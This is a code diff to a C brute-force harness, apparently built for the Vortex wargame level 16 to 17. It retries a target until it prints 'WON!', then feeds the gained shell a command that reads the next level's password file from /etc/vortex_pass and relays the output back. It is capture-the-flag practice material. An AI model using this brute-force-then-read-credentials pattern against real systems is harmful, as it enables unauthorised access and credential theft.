@@ -30,7 +30,7 @@ static void *drain(void *arg) {
     int carry = 0;
     while (1) {
         int g = read(c2p_r, b, sizeof b);
-        if (g <= 0) break;
+        if (g <= 0 || won) break;   /* stop draining once we win: the pump owns the pipe */
         /* sniff for "WON!" (57 4f 4e 21) possibly split across reads */
         for (int i = 0; i < g; i++) {
             if (b[i] == 0x57) carry = 1;
@@ -86,21 +86,31 @@ int main(void) {
             printf("[%lu] *** WON! after %lu guesses (%.0f/s avg) - typing command block\n",
                    (unsigned long)time(NULL), total,
                    (double)total / (double)(time(NULL) - t0 + 1));
-            /* leading \n ends the pending noise line; then the real command */
+            /* leading \n ends the pending noise line; then the real command.
+             * NO file redirects: the win shell runs as uid vortex17 which can
+             * write NOWHERE we can read back (vortex16-only dirs, /tmp without
+             * o+x). The password must come back through the pipe -> pty. */
             write(p2c[1], "\n", 1);
             const char *cmd =
-                "id > /run/user/5016/WIN.txt 2>&1; "
-                "cat /etc/vortex_pass/vortex17 >> /run/user/5016/WIN.txt\n";
+                "id; cat /etc/vortex_pass/vortex17; cat /etc/vortex_pass/vortex17; echo GRIND-PW-DONE\n";
             write(p2c[1], cmd, strlen(cmd));
-            sleep(3);
-            const char *flag = "touch /run/user/5016/WIN.flag\n";
-            write(p2c[1], flag, strlen(flag));
-            sleep(3);
-            printf("[%lu] command block sent; WIN.txt/WIN.flag should exist\n",
-                   (unsigned long)time(NULL));
-            /* keep the child alive: wait without closing */
+            /* pump the win shell's stdout (c2p) to OUR stdout (the pty) until
+             * EOF: the id + password + done-marker appear in the session log */
+            close(p2c[1]);          /* EOF the shell's stdin after the block */
+            unsigned char b[4096];
+            int g;
+            while ((g = read(c2p[0], b, sizeof b)) > 0) {
+                ssize_t off = 0;
+                while (off < g) {
+                    ssize_t w = write(1, b + off, g - off);
+                    if (w <= 0) break;
+                    off += w;
+                }
+            }
+            close(c2p[0]);
             int st; waitpid(pid, &st, 0);
-            close(p2c[1]); close(c2p[0]);
+            printf("[%lu] win shell finished - password above\n",
+                   (unsigned long)time(NULL));
             return 0;
         }
         /* child died (miss-exit or crash): reap and retry */
